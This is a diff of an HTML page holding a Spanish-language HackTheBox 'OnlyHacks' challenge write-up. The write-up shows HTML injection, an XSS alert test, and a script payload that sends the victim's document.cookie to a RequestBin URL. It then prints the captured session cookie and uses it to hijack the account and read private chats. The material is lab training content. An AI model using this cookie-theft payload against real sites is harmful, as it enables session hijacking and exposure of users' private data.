@@ -67,7 +67,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -221,18 +221,18 @@
 </h1>
 <p>Empezamos el desafío con la IP que nos proporciona <code>HackTheBox</code>, la cual es <code>154.57.164.78:32621</code>.</p>
 <p>Al entrar a la IP nos encontramos con la siguiente página web</p>
-<img alt="Captura de OnlyHacks Web Challenge: Solución" width="1435" height="861" decoding="async" src="/images/Pasted image 20260402000024.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Solución" width="1435" height="861" decoding="async" src="/images/Pasted image 20260402000024.png">
 <p>Vemos que podemos iniciar sesión y registrarnos, como no tenemos credenciales válidas procedemos a registrarnos</p>
 <p><strong>NOTA:</strong> Por alguna razón, para que nuestro registro funcione, es necesario subir una foto en <code>Profile Picture</code></p>
-<img alt="Captura de OnlyHacks Web Challenge: Solución" width="543" height="750" loading="lazy" decoding="async" src="/images/Pasted image 20260402000212.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Solución" width="543" height="750" loading="lazy" decoding="async" src="/images/Pasted image 20260402000212.png">
 <p>Una vez registrados entraremos al <code>Dashboard</code>, donde nos aparecen personas a las que podemos darle match o no</p>
-<img alt="Captura de OnlyHacks Web Challenge: Solución" width="1914" height="785" loading="lazy" decoding="async" src="/images/Pasted image 20260402000300.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Solución" width="1914" height="785" loading="lazy" decoding="async" src="/images/Pasted image 20260402000300.png">
 <p>Si vamos a <code>Matches</code> nos aparecen los match con sus respectivos chats</p>
-<img alt="Captura de OnlyHacks Web Challenge: Solución" width="990" height="585" loading="lazy" decoding="async" src="/images/Pasted image 20260402000331.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Solución" width="990" height="585" loading="lazy" decoding="async" src="/images/Pasted image 20260402000331.png">
 <p>En el chat procedemos a probar si el campo interpreta etiquetas html con el siguiente payload</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>Hola,&lt;<span style="color:#7ee787">h1</span>&gt;amiga&lt;/<span style="color:#7ee787">h1</span>&gt;
 </span></span></code></pre></div><p>Y vemos que la web lo interpreta, lo cual da señal de la mala implementación de la web</p>
-<img alt="Captura de OnlyHacks Web Challenge: Solución" width="927" height="493" loading="lazy" decoding="async" src="/images/Pasted image 202604020006511.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Solución" width="927" height="493" loading="lazy" decoding="async" src="/images/Pasted image 202604020006511.png">
 <h2 id="explotando-xss">
   Explotando XSS
   <a class="heading-link" href="#explotando-xss">
@@ -243,7 +243,7 @@
 <p>Sabiendo que la web interpreta las etiquetas HTML ahora podemos probar si es que es vulnerable a <code>XSS</code>, con el siguiente payload</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>que tal &lt;script&gt;alert<span style="color:#ff7b72;font-weight:bold">(</span><span style="color:#a5d6ff">&#39;XSS&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>&lt;/script&gt;
 </span></span></code></pre></div><p>Vemos que nos aparece la alerta, por lo cual concluimos que la web es vulnerable a un ataque <code>XSS</code></p>
-<img alt="Captura de OnlyHacks Web Challenge: Explotando XSS" width="912" height="480" loading="lazy" decoding="async" src="/images/Pasted image 20260402000900.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Explotando XSS" width="912" height="480" loading="lazy" decoding="async" src="/images/Pasted image 20260402000900.png">
 <h2 id="cookie-hijacking">
   Cookie Hijacking
   <a class="heading-link" href="#cookie-hijacking">
@@ -254,22 +254,22 @@
 <p>Sabiendo que la web interpreta código <code>Javascript</code>, podemos insertar un payload que robe la cookie de la persona que vea el mensaje.
 El problema radica en el funcionamiento del laboratorio, como no estamos conectados por <code>VPN</code>, no tenemos forma de utilizar nuestra IP para obtener la petición mediante la cual obtendríamos la cookie, por lo tanto utilizaremos la web <code>Request Bin</code> (<a href="https://requestbin.whapi.cloud/"  class="external-link" target="_blank" rel="noopener">https://requestbin.whapi.cloud/</a>)</p>
 <p>Le damos a <code>Create a RequestBin</code></p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="1597" height="524" loading="lazy" decoding="async" src="/images/Pasted image 20260402001324.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="1597" height="524" loading="lazy" decoding="async" src="/images/Pasted image 20260402001324.png">
 <p>y copiamos el link que nos aparece en la parte superior derecha</p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="1535" height="545" loading="lazy" decoding="async" src="/images/Pasted image 20260402001415.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="1535" height="545" loading="lazy" decoding="async" src="/images/Pasted image 20260402001415.png">
 <p>Este link <code>http://requestbin.whapi.cloud/1se0hy01</code> lo integraremos a nuestro payload para obtener la cookie de la víctima.</p>
 <p>El payload que utilizaremos es el siguiente</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>&lt;script&gt;document.location<span style="color:#ff7b72;font-weight:bold">=</span><span style="color:#a5d6ff">&#39;http://requestbin.whapi.cloud/1se0hy01/index.php?c=&#39;</span>+document.cookie;&lt;/script&gt;
 </span></span></code></pre></div><p>Lo mandamos en el chat de la siguiente forma</p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="931" height="510" loading="lazy" decoding="async" src="/images/Pasted image 20260402001628.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="931" height="510" loading="lazy" decoding="async" src="/images/Pasted image 20260402001628.png">
 <p>y al recargar la página de <code>Request Bin</code>, obtenemos la petición con la Cookie de sesión de la víctima <code>eyJ1c2VyIjp7ImlkIjo1LCJ1c2VybmFtZSI6ImNlbGVybzAifX0.ac3cOA.JkuMO5aS_6oFkXOIyXaHvjC5Kis</code></p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="1589" height="584" loading="lazy" decoding="async" src="/images/Pasted image 20260402002020.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="1589" height="584" loading="lazy" decoding="async" src="/images/Pasted image 20260402002020.png">
 <p>Ahora podemos reemplazar nuestra cookie, por la que obtuvimos de la víctima</p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="656" height="109" loading="lazy" decoding="async" src="/images/Pasted image 20260402001958.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="656" height="109" loading="lazy" decoding="async" src="/images/Pasted image 20260402001958.png">
 <p>Y recargando la página, entramos al perfil de la víctima</p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="986" height="527" loading="lazy" decoding="async" src="/images/Pasted image 20260402002131.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="986" height="527" loading="lazy" decoding="async" src="/images/Pasted image 20260402002131.png">
 <p>Donde podemos leer sus chats privados, encontrando la <code>flag</code> y terminando el <code>Challenge</code></p>
-<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="907" height="495" loading="lazy" decoding="async" src="/images/Pasted image 20260402002155.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de OnlyHacks Web Challenge: Cookie Hijacking" width="907" height="495" loading="lazy" decoding="async" src="/images/Pasted image 20260402002155.png">
 
       </div>
 
